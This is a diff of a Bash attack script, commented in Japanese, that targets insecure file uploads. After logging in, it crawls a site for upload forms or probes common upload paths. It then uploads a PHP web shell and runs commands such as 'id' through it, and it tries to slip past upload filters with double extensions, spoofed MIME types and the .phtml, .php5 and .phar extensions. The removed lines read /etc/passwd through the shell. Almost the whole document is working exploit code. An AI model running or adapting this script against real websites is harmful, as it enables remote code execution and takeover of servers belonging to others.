@@ -1,6 +1,6 @@
 #!/bin/bash
 # 安全でないファイルアップロード
-# PHP ウェブシェルをアップロードしてリモートコード実行
+# クロールでファイルアップロードフォームを発見してウェブシェルを送信
 
 source "$(dirname "$0")/common.sh"
 
@@ -13,75 +13,115 @@ log "ログイン: $EMAIL"
 login "$EMAIL" "$PASS" > /dev/null
 sleep_delay
 
-# ウェブシェルペイロード
-WEBSHELL='<?php system($_GET["cmd"]); ?>'
-WEBSHELL_ADVANCED='<?php if(isset($_REQUEST["cmd"])){ $cmd=$_REQUEST["cmd"]; system($cmd); } ?>'
-
-# Step1: 無害なファイルで動作確認
-log "Step1: テキストファイルをアップロード..."
-CSRF=$(get_csrf "/files")
-echo "test content" > /tmp/test.txt
-STATUS=$(curl -s -o /dev/null -w "%{http_code}" \
-    -c "$COOKIE_JAR" -b "$COOKIE_JAR" \
-    -X POST "$BASE_URL/files/upload" \
-    -F "_token=$CSRF" \
-    -F "file=@/tmp/test.txt;type=text/plain")
-ok "テキストアップロード: HTTP $STATUS"
-sleep_delay
-
-# Step2: PHP ウェブシェルをアップロード
-log "Step2: PHP ウェブシェルをアップロード..."
-echo "$WEBSHELL" > /tmp/shell.php
-CSRF=$(get_csrf "/files")
-RESP=$(curl -s \
-    -c "$COOKIE_JAR" -b "$COOKIE_JAR" \
-    -X POST "$BASE_URL/files/upload" \
-    -F "_token=$CSRF" \
-    -F "file=@/tmp/shell.php;type=application/x-php")
-
-HTTP_CODE=$(curl -s -o /dev/null -w "%{http_code}" \
-    -c "$COOKIE_JAR" -b "$COOKIE_JAR" \
-    -X POST "$BASE_URL/files/upload" \
-    -F "_token=$CSRF" \
-    -F "file=@/tmp/shell.php;type=application/x-php" \
-    -L)
-ok "ウェブシェルアップロード: HTTP $HTTP_CODE"
-sleep_delay
-
-# Step3: アップロードされたウェブシェルのパスを探す
-log "Step3: アップロードされたファイルのパスを探索..."
-FILES_PAGE=$(get "/files")
-SHELL_PATH=$(echo "$FILES_PAGE" | grep -oP 'files/[a-f0-9-]+\.php' | head -1)
-if [ -n "$SHELL_PATH" ]; then
-    ok "ウェブシェルパス発見: /storage/$SHELL_PATH"
-
-    # Step4: ウェブシェルを経由してコマンド実行
-    log "Step4: ウェブシェル経由でコマンド実行..."
-    SHELL_URL="$BASE_URL/storage/$SHELL_PATH"
-    CMD_RESP=$(curl -s "$SHELL_URL?cmd=id")
-    if echo "$CMD_RESP" | grep -qi "uid="; then
-        ok "!!! RCE 成功: $CMD_RESP !!!"
-        log "コマンド: whoami"
-        curl -s "$SHELL_URL?cmd=whoami"
-        log "コマンド: cat /etc/passwd"
-        curl -s "$SHELL_URL?cmd=cat+/etc/passwd" | head -5
-    else
-        warn "ウェブシェルが実行されなかった: $CMD_RESP"
-    fi
-else
-    warn "ウェブシェルのパスが見つからない"
+# Step1: クロールしてファイルアップロードフォームを発見
+log "Step1: サイトをクロールしてファイルアップロードフォームを発見..."
+if [ ! -f "$DISCOVERED_URLS" ]; then
+    crawl_site
 fi
 
-# Step5: 二重拡張子でフィルター回避を試みる
-log "Step5: 二重拡張子 .php.jpg でアップロード..."
-cp /tmp/shell.php /tmp/shell.php.jpg
-CSRF=$(get_csrf "/files")
-curl -s -o /dev/null \
-    -c "$COOKIE_JAR" -b "$COOKIE_JAR" \
-    -X POST "$BASE_URL/files/upload" \
-    -F "_token=$CSRF" \
-    -F "file=@/tmp/shell.php.jpg;type=image/jpeg"
-ok "二重拡張子アップロード完了"
+UPLOAD_ENDPOINTS=()
+log "Step2: アップロード系フォームを探索..."
+while IFS= read -r path; do
+    BODY=$(get "$path")
+    # multipart/form-data または type=file を持つフォームを探す
+    HAS_FILE=$(echo "$BODY" | grep -ciE 'type=["\']?file["\']?|enctype=["\']?multipart')
+    if [ "$HAS_FILE" -gt 0 ]; then
+        ACTION=$(echo "$BODY" | grep -oP 'action="\K/[^"]+' | head -1)
+        ok "ファイルアップロードフォーム発見: $path (action=$ACTION)"
+        [ -n "$ACTION" ] && UPLOAD_ENDPOINTS+=("$ACTION") || UPLOAD_ENDPOINTS+=("$path")
+    fi
+    sleep 0.1
+done < <(head -40 "$DISCOVERED_URLS" 2>/dev/null)
+sleep_delay
 
-rm -f /tmp/test.txt /tmp/shell.php /tmp/shell.php.jpg
+# フォームのactionからも探す
+UPLOAD_FORMS=$(find_forms_matching "(upload|file|attach|import)")
+for action in $UPLOAD_FORMS; do
+    ok "アップロード系フォーム発見: $action"
+    UPLOAD_ENDPOINTS+=("$action")
+done
+
+# クロールで見つからなければよくあるパスを試す
+if [ ${#UPLOAD_ENDPOINTS[@]} -eq 0 ]; then
+    log "クロールで未発見。よくあるアップロードパスを試行..."
+    FALLBACK=("/files/upload" "/upload" "/api/upload" "/attachments" "/media/upload" "/import")
+    for path in "${FALLBACK[@]}"; do
+        CODE=$(curl -s -o /dev/null -w "%{http_code}" \
+            -c "$COOKIE_JAR" -b "$COOKIE_JAR" "$BASE_URL$path")
+        if [ "$CODE" != "404" ] && [ "$CODE" != "000" ]; then
+            ok "アップロードパス候補: $path (HTTP $CODE)"
+            UPLOAD_ENDPOINTS+=("$path")
+        fi
+        sleep 0.2
+    done
+fi
+sleep_delay
+
+# Step3: 発見したエンドポイントにウェブシェルをアップロード
+WEBSHELL='<?php system($_GET["cmd"]); ?>'
+
+for endpoint in $(printf '%s\n' "${UPLOAD_ENDPOINTS[@]}" | sort -u | head -3); do
+    log "アップロード対象: $endpoint"
+
+    # まず正常なテキストファイルでCSRFトークンを確認しながら動作確認
+    CSRF=$(get_csrf "$(echo "$endpoint" | sed 's|/upload||; s|/files.*||')/")
+    [ -z "$CSRF" ] && CSRF=$(get_csrf "/dashboard")
+
+    log "Step3a: 正常ファイルで動作確認..."
+    echo "hello" > /tmp/test_upload.txt
+    NORMAL_CODE=$(curl -s -o /dev/null -w "%{http_code}" \
+        -c "$COOKIE_JAR" -b "$COOKIE_JAR" \
+        -X POST "$BASE_URL$endpoint" \
+        -F "_token=$CSRF" \
+        -F "file=@/tmp/test_upload.txt;type=text/plain")
+    ok "テキストアップロード: HTTP $NORMAL_CODE"
+    sleep_delay
+
+    log "Step3b: PHPウェブシェルをアップロード..."
+    echo "$WEBSHELL" > /tmp/shell.php
+    CSRF=$(get_csrf "/dashboard")
+
+    RESP=$(curl -s \
+        -c "$COOKIE_JAR" -b "$COOKIE_JAR" \
+        -X POST "$BASE_URL$endpoint" \
+        -F "_token=$CSRF" \
+        -F "file=@/tmp/shell.php;type=application/x-php")
+    ok "PHPウェブシェルアップロード完了"
+
+    # アップロードされたファイルのパスを応答から探す
+    SHELL_PATH=$(echo "$RESP" | grep -oP '(/storage|/uploads|/files)/[^"<\s]+\.php' | head -1)
+    if [ -n "$SHELL_PATH" ]; then
+        ok "ウェブシェルパス発見: $SHELL_PATH"
+        CMD_RESP=$(curl -s "$BASE_URL$SHELL_PATH?cmd=id")
+        if echo "$CMD_RESP" | grep -qi "uid="; then
+            ok "!!! RCE成功: $CMD_RESP !!!"
+        fi
+    fi
+
+    log "Step3c: 二重拡張子・MIMEタイプ偽装を試行..."
+    cp /tmp/shell.php /tmp/shell.php.jpg
+    CSRF=$(get_csrf "/dashboard")
+    curl -s -o /dev/null \
+        -c "$COOKIE_JAR" -b "$COOKIE_JAR" \
+        -X POST "$BASE_URL$endpoint" \
+        -F "_token=$CSRF" \
+        -F "file=@/tmp/shell.php.jpg;type=image/jpeg"
+    ok "二重拡張子アップロード完了"
+
+    # .phtml / .php5 などの代替拡張子
+    for ext in phtml php5 php7 phar; do
+        cp /tmp/shell.php /tmp/shell.$ext
+        CSRF=$(get_csrf "/dashboard")
+        curl -s -o /dev/null \
+            -c "$COOKIE_JAR" -b "$COOKIE_JAR" \
+            -X POST "$BASE_URL$endpoint" \
+            -F "_token=$CSRF" \
+            -F "file=@/tmp/shell.$ext;type=image/jpeg"
+        ok "代替拡張子 .$ext アップロード完了"
+        sleep 0.3
+    done
+    sleep_delay
+done
+
+rm -f /tmp/test_upload.txt /tmp/shell.php /tmp/shell.php.jpg /tmp/shell.phtml /tmp/shell.php5 /tmp/shell.php7 /tmp/shell.phar
 log "ファイルアップロード攻撃完了"
